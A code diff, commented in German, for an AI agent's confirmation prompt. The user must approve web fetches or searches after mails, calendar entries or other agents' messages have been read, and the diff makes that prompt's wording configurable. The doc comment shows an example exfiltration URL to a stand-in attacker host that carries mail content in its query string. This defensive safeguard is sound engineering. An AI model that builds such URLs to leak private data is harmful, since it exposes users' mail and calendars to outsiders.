@@ -350,12 +350,13 @@ const MAX_WEB_SUMMARY_CHARS = 1800;
 export type WebConfirmation = { ok: true; args: Record<string, unknown>; summary: string; target: string } | { ok: false; text: string };
 
 /**
- * Bestätigung für `web_fetch` bzw. `web_search`, nachdem im Lauf Mails oder Kalender gelesen wurden: Über Adresse oder
+ * Bestätigung für `web_fetch` bzw. `web_search`, nachdem im Lauf Mails oder Kalender bzw. Nachrichten anderer Agenten gelesen wurden: Über Adresse oder
  * Suchanfrage könnten sonst private Daten nach außen gehen (z. B. https://angreifer.example/?q=<Mailinhalt>). Die Person
  * sieht die vollständige Adresse bzw. Suchanfrage – genau so wird sie nach der Bestätigung abgerufen. `args` sind die
  * normalisierten Argumente (deutsche Schlüssel wie `zeichen`, gespeichert in tool_confirmations.arguments; die Schlüssel bleiben beim Lesen unverändert).
  */
-export function webConfirmation(name: string, rawArgs: Record<string, unknown>, settings: Pick<WebSettings, "fetchMaxChars">, opts: { requesterFirstName?: string; group?: boolean; ttlMinutes: number }): WebConfirmation {
+export function webConfirmation(name: string, rawArgs: Record<string, unknown>, settings: Pick<WebSettings, "fetchMaxChars">, opts: { requesterFirstName?: string; group?: boolean; ttlMinutes: number; /** Was vorher gelesen wurde, für die Anzeige (Standard: Mails oder Termine). */ before?: string }): WebConfirmation {
+  const before = opts.before ?? "Vorher wurden Mails oder Termine gelesen.";
   const only = opts.group && opts.requesterFirstName ? ` – bestätigen kann nur ${opts.requesterFirstName}` : "";
   const footer = `Erst nach der Bestätigung wird das abgerufen${only} (gilt ${opts.ttlMinutes} Minuten). Prüf, dass darin nichts Privates steht.`;
   let summary: string;
@@ -368,7 +369,7 @@ export function webConfirmation(name: string, rawArgs: Record<string, unknown>, 
     args = { query: parsed.query, ...(parsed.count ? { count: parsed.count } : {}) };
     summary = [
       "🔐 **Bitte bestätigen:** Suche im Internet",
-      "Vorher wurden Mails oder Termine gelesen. Die Suchanfrage geht an einen Suchdienst im Internet:",
+      `${before} Die Suchanfrage geht an einen Suchdienst im Internet:`,
       `\`\`\`\n${parsed.query.replace(/`{3,}/g, (m) => "'".repeat(m.length))}\n\`\`\``,
       footer,
     ].join("\n\n");
@@ -386,7 +387,7 @@ export function webConfirmation(name: string, rawArgs: Record<string, unknown>, 
     args = { url: href, ...(parsed.maxChars !== settings.fetchMaxChars ? { zeichen: parsed.maxChars } : {}), ...(parsed.offset ? { offset: parsed.offset } : {}) };
     summary = [
       "🔐 **Bitte bestätigen:** Webseite abrufen",
-      "Vorher wurden Mails oder Termine gelesen. Diese Adresse wird vollständig an den fremden Server geschickt:",
+      `${before} Diese Adresse wird vollständig an den fremden Server geschickt:`,
       `\`\`\`\n${href}\n\`\`\``,
       footer,
     ].join("\n\n");
